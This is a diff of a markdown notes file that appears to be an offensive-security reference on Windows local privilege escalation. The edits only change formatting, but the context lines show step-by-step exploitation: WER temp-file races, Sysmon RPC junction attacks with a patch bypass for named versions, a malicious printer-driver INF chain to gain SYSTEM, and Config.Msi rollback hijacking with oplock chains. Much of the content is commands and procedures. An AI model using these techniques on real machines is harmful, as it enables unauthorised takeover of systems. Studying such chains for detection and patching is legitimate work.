@@ -28,6 +28,7 @@ if (!MoveFileW(fileName, newFileName)) {    // Attacker forces failure
 ```
 
 ETW session registry keys (control predicted filename):
+
 ```text
 HKLM\Software\Microsoft\Windows\Windows Error Reporting\EtwSessions
 HKLM\Software\Microsoft\Windows\Windows Error Reporting\DynamicEtwSessions
@@ -36,12 +37,14 @@ HKLM\Software\Microsoft\Windows\Windows Error Reporting\DynamicEtwSessions
 **Steps:**
 
 1. Monitor `%LOCALAPPDATA%\Temp` for `{GUID}` subdir creation:
+
 ```powershell
 $watcher = New-Object System.IO.FileSystemWatcher "%LOCALAPPDATA%\Temp", "*"
 $watcher.NotifyFilter = [System.IO.NotifyFilters]::DirectoryName
 $watcher.EnableRaisingEvents = $true
 Register-ObjectEvent $watcher Created -Action { Write-Host "Created: $($Event.SourceEventArgs.FullPath)" }
 ```
+
 1. Trigger WER: `powershell -Command "[Environment]::FailFast('Error')"`
 2. Delete `.buf.etl` immediately after appears → forces `MoveFileW` failure
 3. Convert `{GUID}` dir to mount point → `\RPC Control`
@@ -59,12 +62,14 @@ Sysmon ClipboardChange RPC reachable by any local user → SYSTEM writes clipboa
 **Affected:** Sysmon 12.0–14.12 (fixed 14.13). Prereq: ClipboardChange NOT in Sysmon config.
 
 **Direct junction attack (Sysmon < 14.11):**
+
 ```cmd
 mklink /J C:\Sysmon C:\Windows\System32\DriverStore\FileRepository\<printer-driver-dir>
 REM Trigger ClipboardChange RPC → SYSTEM write/delete redirected through junction → deletes target .INF
 ```
 
 **Patch bypass via DACL race (Sysmon 14.11–14.12):**
+
 ```
 1. Let Sysmon CreateDirectory C:\Sysmon (don't pre-create)
 2. Open handle to C:\Sysmon immediately after CreateDirectory (before SetFileSecurity)
@@ -73,6 +78,7 @@ REM Trigger ClipboardChange RPC → SYSTEM write/delete redirected through junct
 ```
 
 **Full chain — arb delete → SYSTEM shell via printer driver:**
+
 ```powershell
 # Step 1: Arb delete — junction C:\Sysmon → printer driver INF dir
 mklink /J C:\Sysmon "C:\Windows\System32\DriverStore\FileRepository\<printer-driver-dir>"
@@ -84,6 +90,7 @@ mklink /J C:\Sysmon "C:\Windows\System32\DriverStore\FileRepository\<printer-dri
 ```
 
 Malicious printer driver INF:
+
 ```ini
 [DestinationDirs]
 DefaultDestDir = 11  ; %windir%\System32
@@ -112,7 +119,7 @@ rundll32 printui.dll,PrintUIEntry /ia /m "<DriverName>" /f "<path-to-modified-IN
 **Techniques summary:**
 
 | Technique | Description |
-| ---|---|
+| --- | --- |
 | RPC-triggered SYSTEM file ops | Low-priv sends data via RPC → SYSTEM writes/deletes |
 | Directory junction attack | `C:\Sysmon` junction redirects SYSTEM I/O |
 | DACL race condition | Open handle before `SetFileSecurity` applies restrictive ACL |
@@ -139,7 +146,7 @@ Get-Item "C:\Windows\System32\<filename_written_by_service>"
 Primitives reference:
 
 | Primitive | Abuse Pattern |
-|---|---|
+| --- | --- |
 | Arb file delete | Delete `.INF` → force driver reinstall → supply malicious INF w/ DLL copy directive |
 | Arb file delete | Delete `C:\Config.Msi::$INDEX_ALLOCATION` → enables Config.Msi rollback hijack |
 | Arb file write | Write DLL to System32 via junction → trigger sideloading by privileged process |
@@ -154,6 +161,7 @@ Windows Installer stores rollback data in `C:\Config.Msi` (`.rbs` changes, `.rbf
 **Primary escalation chain from any SYSTEM-level arb file/folder delete primitive.**
 
 **Stage 1: Force `C:\Config.Msi` to persist:**
+
 ```
 1. Install custom .msi (UAC compliant, custom actions w/ named sync events)
 2. Initiate uninstall → installer moves file to C:\Config.Msi as .rbf backup
@@ -170,6 +178,7 @@ Windows Installer stores rollback data in `C:\Config.Msi` (`.rbs` changes, `.rbf
 - Folder contents delete: junction + oplock chain
 
 **Oplock chain for folder contents delete → folder delete:**
+
 ```
 1. Create temp\folder1\file1.txt; set oplock on file1.txt
 2. Wait for SYSTEM to enumerate + try to delete file1.txt → oplock fires
@@ -181,6 +190,7 @@ Windows Installer stores rollback data in `C:\Config.Msi` (`.rbs` changes, `.rbf
 ```
 
 **Stage 2: Hijack rollback:**
+
 ```
 1. Recreate C:\Config.Msi w/ weak DACLs, hold WRITE_DAC handle
 2. Install .msi again w/ ERROROUT variable set
